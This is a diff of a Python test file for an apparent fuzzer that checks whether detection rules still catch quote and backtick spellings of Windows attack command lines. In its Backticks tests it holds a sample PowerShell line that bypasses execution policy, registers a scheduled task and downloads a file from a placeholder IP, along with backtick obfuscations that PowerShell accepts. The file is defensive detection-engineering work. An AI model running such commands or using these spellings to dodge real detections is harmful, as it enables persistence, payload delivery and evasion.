@@ -234,10 +234,11 @@ class WiderSpellings(unittest.TestCase):
         import yaml
         doc = yaml.safe_load(fuzz.PROGRAMS.read_text(encoding="utf-8"))
         self.assertTrue(doc["programs"])
+        self.assertLessEqual({*fuzz.QUOTE_FORMS, *fuzz.TICK_FORMS}, set(doc["forms"]), "every spelling the gate writes is described")
         for program, forms in doc["programs"].items():
             self.assertEqual(program, program.lower())
             for form, row in forms.items():
-                self.assertIn(form, fuzz.QUOTE_FORMS, program)
+                self.assertIn(form, doc["forms"], program)
                 self.assertIn(row["state"], ("accepted", "refused"), program)
                 self.assertIn(row["run"], doc["runs"], program)
                 self.assertTrue(row["command"] and row["saw"], f"{program} {form}")
@@ -246,8 +247,9 @@ class WiderSpellings(unittest.TestCase):
         import fuzz
         report = fuzz.fuzz("T1685.005_event_log_clearing")["T1685.005_event_log_clearing"]
         self.assertFalse(report["bypasses"])
-        self.assertEqual({row["shadow"] for row in report["shadowed"]}, {"quote_inside_wevtutil_verb"})
-        self.assertTrue(all(":arg_" in row["id"] for row in report["shadowed"]), "a shadow answers for proven spellings only")
+        self.assertEqual({row["shadow"] for row in report["shadowed"]}, {"quote_inside_wevtutil_verb", "quote_inside_cmdlet_name"})
+        self.assertTrue(all(":arg_" in row["id"] or ":ps_tick_" in row["id"] for row in report["shadowed"]),
+                        "a shadow answers for quotes and backticks inside a word and for nothing else")
         schtasks = fuzz.fuzz("T1053.005_schtasks")["T1053.005_schtasks_suspicious_creation"]
         self.assertFalse(schtasks["bypasses"])
         self.assertEqual({row["shadow"] for row in schtasks["shadowed"]}, {"quote_inside_switch_or_action"})
@@ -262,6 +264,82 @@ class WiderSpellings(unittest.TestCase):
             out = tool("certify", "rule.yml", cwd=Path(tmp))
         self.assertIn("may slip", out.stdout)
         self.assertIn("run each once against the program the rule names", out.stdout)
+
+
+class Backticks(unittest.TestCase):
+    """A backtick is written into PowerShell code only where Windows PowerShell was seen to accept one on a lab host."""
+
+    POWERSHELL = "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe"
+    LINE = ("powershell.exe -NoProfile -ExecutionPolicy Bypass -c \"Register-ScheduledTask -TaskName t -Xml (Get-Content C:\\Users\\Public\\t.xml -Raw); "
+            "[System.IO.File]::Exists('C:\\Windows\\Temp\\a'); iwr https://203.0.113.10/a -OutFile ${env:TEMP}\\a; $env:APPDATA\"")
+
+    def forms(self, image: str = POWERSHELL, line: str = LINE, **tiers) -> dict:
+        import fuzz
+        return {name: (cat, new["CommandLine"]) for name, cat, new in fuzz.variants({"Image": image, "CommandLine": line}, **tiers)
+                if name.startswith("ps_tick_")}
+
+    def test_each_form_is_written_where_it_was_accepted(self):
+        import fuzz
+        got = self.forms(proven=True)
+        self.assertEqual(set(got), set(fuzz.TICK_FORMS))
+        self.assertEqual({cat for cat, _line in got.values()}, {"proven"})
+        self.assertIn("Register-Sc`heduledTask", got["ps_tick_cmdlet"][1])
+        self.assertIn("Get-C`ontent", got["ps_tick_cmdlet"][1])
+        self.assertIn("Register-Sch`EduledTask", got["ps_tick_cmdlet_capital"][1], "an escape letter is written as a capital")
+        self.assertIn("C:\\U`sers\\Pub`lic\\t.`xml", got["ps_tick_path"][1])
+        self.assertIn("C:\\Us`Ers\\Pu`Blic\\t.xml", got["ps_tick_path_capital"][1])
+        self.assertIn("https`://203.0.113.10", got["ps_tick_url"][1])
+        self.assertIn("${env:TE`MP}", got["ps_tick_braced_variable"][1])
+
+    def test_no_backtick_is_written_where_it_was_refused(self):
+        for name, (_cat, line) in self.forms(proven=True).items():
+            self.assertIn("powershell.exe -NoProfile -ExecutionPolicy Bypass -c ", line, f"{name}: the host's own switches")
+            self.assertIn("-TaskName t -Xml (", line, f"{name}: parameter names")
+            self.assertIn("-Raw);", line, f"{name}: parameter names")
+            self.assertIn("[System.IO.File]::Exists(", line, f"{name}: a type and a member")
+            self.assertIn("'C:\\Windows\\Temp\\a'", line, f"{name}: single-quoted text")
+            self.assertIn("$env:APPDATA", line, f"{name}: a variable with no braces")
+
+    def test_a_backtick_never_stands_before_a_lower_case_escape_letter(self):
+        import re
+
+        import fuzz
+        from common import load_detections
+        seen = 0
+        for d in load_detections():
+            for event in d.tests("true_positive"):
+                for name, _cat, new in fuzz.variants(event, wider=True):
+                    if name.startswith("ps_tick_"):
+                        seen += 1
+                        self.assertIsNone(re.search("`[0abefnrtuv]", new["CommandLine"]), f"{d.id} {name}: {new['CommandLine']}")
+        self.assertGreater(seen, 30)
+
+    def test_the_gate_writes_them_for_windows_powershell_and_the_wider_tier_for_pwsh(self):
+        pwsh = "C:\\Program Files\\PowerShell\\7\\pwsh.exe"
+        self.assertFalse(self.forms(image=pwsh, proven=True), "never run against pwsh, so not in the gate")
+        self.assertEqual({cat for cat, _line in self.forms(image=pwsh, wider=True).values()}, {"plausible"})
+        self.assertFalse(self.forms(), "the rule's own set is unchanged")
+        renamed = self.forms(image="C:\\Users\\Public\\host.exe", proven=True)
+        self.assertFalse(renamed, "a file that is not PowerShell by name or by its version resource gets none")
+
+    def test_a_process_that_is_not_powershell_gets_none(self):
+        self.assertFalse(self.forms(image="C:\\Windows\\System32\\cmd.exe", line="cmd.exe /c Register-ScheduledTask C:\\Users\\Public\\a", wider=True))
+
+    def test_a_shadow_answers_for_them_in_both_tiers(self):
+        import fuzz
+        for wider in (False, True):
+            report = fuzz.fuzz("T1053.005_powershell", wider=wider)["T1053.005_powershell_scheduled_task_creation"]
+            self.assertFalse(report["bypasses"], f"wider={wider}")
+            ticked = [row for row in report["shadowed"] if ":ps_tick_" in row["id"]]
+            self.assertEqual({row["shadow"] for row in ticked}, {"quote_inside_cmdlet_name"})
+            self.assertGreater(len(ticked), 25)
+
+    def test_the_summary_names_what_each_kind_of_spelling_was_tried_against(self):
+        import fuzz
+        quoted, ticked = fuzz.proven_lines()
+        self.assertIn("tried against schtasks.exe, wevtutil.exe; not tried against rundll32.exe, wmic.exe, which refused it", quoted)
+        self.assertIn("a backtick inside a command name", ticked)
+        self.assertTrue(ticked.endswith("tried against powershell.exe"))
 
 
 class TheScan(unittest.TestCase):
